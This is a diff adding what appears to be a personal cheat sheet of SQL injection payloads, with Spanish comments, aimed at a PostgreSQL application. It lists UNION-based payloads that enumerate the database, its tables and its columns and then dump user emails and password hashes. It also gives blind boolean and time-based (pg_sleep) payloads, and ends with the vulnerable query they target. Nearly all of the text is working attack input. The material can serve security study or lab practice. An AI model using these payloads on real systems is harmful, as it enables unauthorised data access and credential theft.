@@ -1,0 +1,35 @@
+
+-- Enumerar la base de datos
+' UNION SELECT 1, '', '', current_database(), TRUE --
+
+-- Enumerar las tablas de la base
+' UNION SELECT 1, (SELECT string_agg(table_name,',') FROM
+information_schema.tables WHERE table_schema='public'), '', '', TRUE --
+
+-- Enumerar columnas de una table
+' UNION SELECT 1, (SELECT string_agg(column_name,',') FROM information_schema.columns WHERE table_schema='public' AND table_name='usuario'), '', '', TRUE --
+
+-- Extraer datos de la table
+' UNION SELECT 1, (SELECT string_agg(email || ':' || password_hash,'') FROM usuario), '', '', TRUE --
+
+
+-- BLINND Attacks
+-- Extraer el nombre de la base de datos
+' UNION SELECT 1, '', '', '', TRUE WHERE current_database() LIKE 'a%'--
+
+--Verfificar el nombre de la table
+' UNION SELECT 1, '', '', '', TRUE FROM information_schema.tables WHERE current_database()='usuarios' AND table_name LIKE 'a%'--
+
+-- Verificar el nombre de la base en base a tiempo
+' AND (SELECT CASE WHEN current_database() LIKE 'a%' THEN pg_sleep(15) ELSE NULL END) IS NULL --
+
+
+
+
+
+
+
+
+
+
+SELECT id, nombre, primer_apellido, email, activo FROM usuario WHERE nombre = ''' 
